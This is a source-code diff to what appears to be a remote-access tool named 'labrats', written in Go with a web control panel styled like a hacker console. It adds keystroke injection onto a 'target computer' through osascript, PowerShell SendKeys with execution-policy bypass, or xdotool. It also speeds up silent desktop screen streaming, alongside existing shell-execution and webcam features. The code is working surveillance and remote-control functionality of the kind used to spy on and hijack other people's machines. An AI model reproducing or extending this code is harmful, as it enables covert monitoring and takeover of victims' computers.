@@ -1446,6 +1446,44 @@ if (-not ([System.Management.Automation.PSTypeName]'Win32Mouse').Type) {
 	}
 }
 
+func handleGhostType(params url.Values, body string) {
+	text := params.Get("text")
+	if text == "" {
+		bodyValues, _ := url.ParseQuery(body)
+		text = bodyValues.Get("text")
+	}
+	if text != "" {
+		dispatchDesktopType(text)
+	}
+}
+
+func dispatchDesktopType(text string) {
+	if text == "" {
+		return
+	}
+	switch runtime.GOOS {
+	case "darwin":
+		escapedText := strings.ReplaceAll(text, "\\", "\\\\")
+		escapedText = strings.ReplaceAll(escapedText, "\"", "\\\"")
+		appleScript := fmt.Sprintf(`tell application "System Events" to keystroke "%s"`, escapedText)
+		_ = exec.Command("/usr/bin/osascript", "-e", appleScript).Run()
+
+	case "windows":
+		psScript := fmt.Sprintf(`
+Add-Type -AssemblyName System.Windows.Forms
+$wshell = New-Object -ComObject WScript.Shell
+$wshell.SendKeys('%s')
+`, strings.ReplaceAll(text, "'", "''"))
+		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Run()
+
+	case "linux":
+		if _, err := exec.LookPath("xdotool"); err == nil {
+			cmd := exec.Command("xdotool", "type", "--clearmodifiers", text)
+			_ = cmd.Run()
+		}
+	}
+}
+
 func executeCommand(cmdStr string) string {
 	cmdStr = strings.TrimSpace(cmdStr)
 	if cmdStr == "" {
@@ -1599,15 +1637,29 @@ func handleShellExec(params url.Values, reqBody string) string {
 	return string(jsonBytes)
 }
 
+var (
+	desktopFrameMutex      sync.Mutex
+	latestDesktopFrame     []byte
+	lastDesktopCaptureTime time.Time
+)
+
 func captureDesktopScreenshot() []byte {
-	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_screen.png")
+	desktopFrameMutex.Lock()
+	if time.Since(lastDesktopCaptureTime) < 40*time.Millisecond && len(latestDesktopFrame) > 0 {
+		data := latestDesktopFrame
+		desktopFrameMutex.Unlock()
+		return data
+	}
+	desktopFrameMutex.Unlock()
+
+	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_screen.jpg")
 	defer os.Remove(tmpFile)
 
 	var cmd *exec.Cmd
 
 	switch runtime.GOOS {
 	case "darwin":
-		cmd = exec.Command("/usr/sbin/screencapture", "-x", "-t", "png", tmpFile)
+		cmd = exec.Command("/usr/sbin/screencapture", "-x", "-t", "jpg", "-q", "50", tmpFile)
 	case "windows":
 		psScript := fmt.Sprintf(`
 Add-Type -AssemblyName System.Drawing
@@ -1616,22 +1668,31 @@ $screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
 $bitmap = New-Object System.Drawing.Bitmap($screen.Width, $screen.Height)
 $graphics = [System.Drawing.Graphics]::FromImage($bitmap)
 $graphics.CopyFromScreen($screen.X, $screen.Y, 0, 0, $bitmap.Size)
-$bitmap.Save('%s', [System.Drawing.Imaging.ImageFormat]::Png)
+$codecs = [System.Drawing.Imaging.ImageCodecInfo]::GetImageEncoders()
+$jpegCodec = $null
+foreach ($c in $codecs) { if ($c.MimeType -eq 'image/jpeg') { $jpegCodec = $c; break } }
+if ($jpegCodec) {
+    $ep = New-Object System.Drawing.Imaging.EncoderParameters(1)
+    $ep.Param[0] = New-Object System.Drawing.Imaging.EncoderParameter([System.Drawing.Imaging.Encoder]::Quality, 55L)
+    $bitmap.Save('%s', $jpegCodec, $ep)
+} else {
+    $bitmap.Save('%s', [System.Drawing.Imaging.ImageFormat]::Jpeg)
+}
 $graphics.Dispose()
 $bitmap.Dispose()
-`, tmpFile)
+`, tmpFile, tmpFile)
 		cmd = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript)
 	case "linux":
 		if _, err := exec.LookPath("scrot"); err == nil {
-			cmd = exec.Command("scrot", tmpFile)
-		} else if _, err := exec.LookPath("import"); err == nil {
-			cmd = exec.Command("import", "-window", "root", tmpFile)
+			cmd = exec.Command("scrot", "-z", "-q", "50", tmpFile)
 		} else if _, err := exec.LookPath("maim"); err == nil {
-			cmd = exec.Command("maim", tmpFile)
+			cmd = exec.Command("maim", "-m", "5", "-f", "jpg", tmpFile)
+		} else if _, err := exec.LookPath("ffmpeg"); err == nil {
+			cmd = exec.Command("ffmpeg", "-f", "x11grab", "-i", ":0.0", "-vframes", "1", "-q:v", "8", "-y", tmpFile)
+		} else if _, err := exec.LookPath("import"); err == nil {
+			cmd = exec.Command("import", "-window", "root", "-quality", "50", tmpFile)
 		} else if _, err := exec.LookPath("gnome-screenshot"); err == nil {
 			cmd = exec.Command("gnome-screenshot", "-f", tmpFile)
-		} else if _, err := exec.LookPath("xwd"); err == nil {
-			cmd = exec.Command("sh", "-c", fmt.Sprintf("xwd -root | convert xwd:- %s", tmpFile))
 		}
 	}
 
@@ -1641,10 +1702,17 @@ $bitmap.Dispose()
 
 	data, err := os.ReadFile(tmpFile)
 	if err == nil && len(data) > 0 {
+		desktopFrameMutex.Lock()
+		latestDesktopFrame = data
+		lastDesktopCaptureTime = time.Now()
+		desktopFrameMutex.Unlock()
 		return data
 	}
 
-	return nil
+	desktopFrameMutex.Lock()
+	cachedData := latestDesktopFrame
+	desktopFrameMutex.Unlock()
+	return cachedData
 }
 
 func startWebcamWorker() {
@@ -2287,6 +2355,11 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       <img id="desktop-feed" style="width: 100%%; height: 100%%; object-fit: contain; display: none; border-radius: 8px; user-select: none; -webkit-user-drag: none; background: transparent; position: relative; z-index: 2;" src="" alt="" onerror="this.style.display='none'">
     </div>
 
+    <div style="margin: 20px auto 10px auto; width: 100%%; max-width: 1040px; display: flex; gap: 10px; box-sizing: border-box;">
+      <input type="text" id="remote-text-input" placeholder="Type text to dispatch onto target computer..." onkeydown="if(event.key==='Enter') sendTargetText()" style="flex: 1; padding: 12px 16px; background: rgba(4, 8, 12, 0.75); border: 1px solid var(--neon-cyan); color: #fff; font-family: 'JetBrains Mono', monospace; font-size: 0.85rem; border-radius: 8px; outline: none; box-sizing: border-box;">
+      <button type="button" onclick="sendTargetText()" class="btn btn-small" style="border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.1) !important; padding: 0 24px !important; font-family: 'Orbitron', sans-serif !important; flex-shrink: 0;">SEND TEXT</button>
+    </div>
+
     <div style="display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; margin-top: 15px;">
       <button id="ghost-toggle-btn" onclick="toggleGhostStream()" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important; min-width: 140px;">START STREAM</button>
       <button onclick="snapGhostScreenshot()" class="btn btn-small" style="border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important;">SNAP SCREENSHOT</button>
@@ -2297,6 +2370,28 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 </div>
 <script>
 let ghostStreamActive = false;
+
+function sendTargetText() {
+  const input = document.getElementById('remote-text-input');
+  const statusEl = document.getElementById('ghost-status');
+  if (!input || !input.value) return;
+  const val = input.value;
+  input.value = '';
+  if (statusEl) {
+    statusEl.innerText = 'STATUS: TYPING_REMOTE_TEXT -> ' + val;
+    statusEl.style.color = 'var(--neon-green)';
+  }
+  fetch(getEndpointUrl('ghost/type?text=' + encodeURIComponent(val)))
+  .then(r => r.json())
+  .then(() => {
+    setTimeout(() => {
+      if (statusEl && ghostStreamActive) {
+        statusEl.innerText = 'STATUS: SCREEN_STREAM_ACTIVE // LIVE_FRAME';
+        statusEl.style.color = 'var(--neon-cyan)';
+      }
+    }, 1500);
+  });
+}
 
 function getEndpointUrl(endpoint) {
   let base = window.location.pathname;
@@ -2342,7 +2437,7 @@ function refreshGhostFrame() {
         statusEl.style.color = 'var(--neon-cyan)';
       }
     }
-    if (ghostStreamActive) setTimeout(refreshGhostFrame, 150);
+    if (ghostStreamActive) setTimeout(refreshGhostFrame, 40);
   })
   .catch(() => {
     if (ghostStreamActive) setTimeout(refreshGhostFrame, 500);
